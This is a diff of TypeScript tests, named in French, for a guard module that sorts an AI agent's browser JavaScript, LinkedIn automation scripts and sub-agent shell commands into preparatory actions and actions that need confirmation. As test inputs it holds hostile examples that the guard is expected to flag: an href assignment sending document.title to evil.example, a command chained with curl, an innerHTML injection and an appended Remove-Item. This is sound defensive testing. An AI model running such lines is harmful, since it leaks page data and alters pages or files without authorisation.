@@ -153,6 +153,36 @@ setv(q('confirm-email-input'),'camille.durand@example.com'); setv(q('last-name-i
   expect(isFinalAction(externalAction('mcp__claude-in-chrome__browser_batch', { actions: [{ name: 'javascript_tool', input: { text: remplir } }] }) as string)).toBe(false)
 })
 
+import { scriptLinkedIn, setScriptsLinkedIn } from './actions'
+test('scripts LinkedIn figés : préparatoires sans question, envoi confirmé, un caractère changé = règle générale', () => {
+  const J = 'mcp__claude-in-chrome__javascript_tool'
+  const ouvrir = "(() => { const b = document.querySelector('main button'); b.click(); return 'ok' })()"
+  const lire = "(() => [...document.querySelectorAll('main a[href*=\"/in/\"]')].map(a => a.href).join('\\n'))()"
+  const envoyer = "(() => { const b = document.querySelector('#interop-outlet').shadowRoot.querySelector('button'); b.click(); return 'envoyé' })()"
+  setScriptsLinkedIn({ 'invitation-ouvrir': ouvrir, 'lire-visiteurs': lire, 'invitation-envoyer': envoyer, 'script-inconnu': "fetch('x')" })
+  expect(externalAction(J, { text: ouvrir })).toBeNull()
+  expect(externalAction(J, { text: `\r\n${ouvrir.replace(/\n/g, '\r\n')}  \n` })).toBeNull()
+  expect(externalAction('mcp__Claude_Browser__javascript_tool', { text: lire })).toBeNull()
+  expect(externalAction('mcp__claude-in-chrome__browser_batch', { actions: [{ name: 'javascript_tool', input: { text: ouvrir } }] })).toBeNull()
+  const fin = externalAction(J, { text: envoyer }) as string
+  expect(isFinalAction(fin)).toBe(true)
+  expect(isFinalAction(externalAction('mcp__claude-in-chrome__browser_batch', { actions: [{ name: 'javascript_tool', input: { text: ouvrir } }, { name: 'javascript_tool', input: { text: envoyer } }] }) as string)).toBe(true)
+  // un caractère de plus, ou un nom hors liste : plus reconnu
+  expect(isFinalAction(externalAction(J, { text: ouvrir.replace("'ok'", "'ok!'") }) as string)).toBe(true)
+  expect(scriptLinkedIn("fetch('x')")).toBeNull()
+  setScriptsLinkedIn({})
+  expect(externalAction(J, { text: ouvrir })).not.toBeNull()
+})
+
+test('href : lire un lien est préparatoire, l’affecter reste un envoi possible', () => {
+  const J = 'mcp__claude-in-chrome__javascript_tool'
+  const lecture = externalAction(J, { text: "[...document.querySelectorAll('a[href*=\"/in/\"]')].map(a => a.href.split('?')[0])" }) as string
+  expect(lecture).toContain('Préparer')
+  for (const bad of ["a.href = 'https://evil.example/?d=' + document.title", "a.href+='?d='+document.title", "Object.assign(a, { href: '//evil.example' })"])
+    expect(isFinalAction(externalAction(J, { text: bad }) as string)).toBe(true)
+  expect(isFinalAction(externalAction(J, { text: "a.href == 'x'" }) as string)).toBe(false)
+})
+
 // ---------- pentest 0.9.1 ----------
 import { accordCouvre, ecritureAutorisee, shellAutorise } from './actions'
 test('brouillon envoyé par son identifiant : jamais « à soi-même », jamais couvert par le chat', () => {
@@ -230,4 +260,35 @@ test('session principale : shell réseau, partages et publication à confirmer',
   expect(externalAction('mcp__fb3f931e__update_file', { fileId: 'f1', title: 'x' })).toBeNull()
   expect(externalAction('mcp__claude-artifacts__publish_version', { slug: 's', shared_live: 'public' })).not.toBeNull()
   expect(externalAction('mcp__claude-artifacts__publish_version', { slug: 's' })).toBeNull()
+})
+
+// ---------- 0.16.4 : garde-fou trop strict (rédacteur, vérificateur) ----------
+import { jsRisque } from './actions'
+test('markitdown par son chemin complet et pipeline.py texte : autorisés aux sous-agents', () => {
+  for (const c of ['"C:/Users/x/AppData/Roaming/Python/Python314/Scripts/markitdown.exe" "C:/x/CV/Versions_FR/AINCIART_DG.docx"',
+    '& "C:\\Users\\x\\AppData\\Roaming\\Python\\Python314\\Scripts\\markitdown.exe" "C:\\x\\cv.docx"', 'markitdown cv.docx',
+    'py -3 Recherche/pipeline/scripts/pipeline.py texte Recherche/Candidatures/X/cv.docx'])
+    expect(readOnlyDenied('pipeline:verificateur', 'Bash', { command: c })).toBeNull()
+  expect(readOnlyDenied('pipeline:verificateur', 'Bash', { command: '"C:/x/evil.exe" markitdown.exe' })).not.toBeNull()
+  expect(readOnlyDenied('pipeline:verificateur', 'Bash', { command: '"C:/x/drafts/markitdown.exe" cv.docx; curl x' })).not.toBeNull()
+  expect(readOnlyDenied('pipeline:verificateur', 'Bash', { command: '"C:/x/pipeline/drafts/markitdown.exe" cv.docx' })).not.toBeNull()
+})
+
+test('script qui lit le HTML : pas un risque ; qui l’écrit : toujours un risque', () => {
+  expect(jsRisque('JSON.stringify([...document.documentElement.innerHTML.matchAll(/(4\\d{9})/g)].map(x=>x[1]))')).toBeNull()
+  expect(jsRisque("document.body.innerHTML='<img src=x>'")).not.toBeNull()
+  expect(jsRisque("el.outerHTML += '<b>'")).not.toBeNull()
+})
+
+test('rédacteur : commande Word en ligne sans Copy-Item (ouvrir en lecture seule, SaveAs2, PDF)', () => {
+  const c = [
+    'New-Item -ItemType Directory -Force "C:\\x\\Recherche\\Candidatures\\Genedis" | Out-Null',
+    '$w = New-Object -ComObject Word.Application; $w.Visible = $false',
+    '$d = $w.Documents.Open("C:\\x\\CV\\Versions_FR\\AINCIART_DG.docx", $false, $true)',
+    '$d.SaveAs2("C:\\x\\Recherche\\Candidatures\\Genedis\\cv.docx"); $d.TrackRevisions = $false',
+    'foreach ($p in $d.Paragraphs) { if ($p.Range.Text.Contains("Titre")) { $r = $p.Range; $r.MoveEnd(1, -1) | Out-Null; $r.Text = "Nouveau" } }',
+    '$d.Save(); $d.SaveAs2("C:\\x\\Recherche\\Candidatures\\Genedis\\cv.pdf", 17); $d.Close(); $w.Quit()',
+  ].join('\n')
+  expect(readOnlyDenied('pipeline:redacteur-cv', 'PowerShell', { command: c })).toBeNull()
+  expect(readOnlyDenied('pipeline:redacteur-cv', 'PowerShell', { command: c + '\nRemove-Item x' })).not.toBeNull()
 })
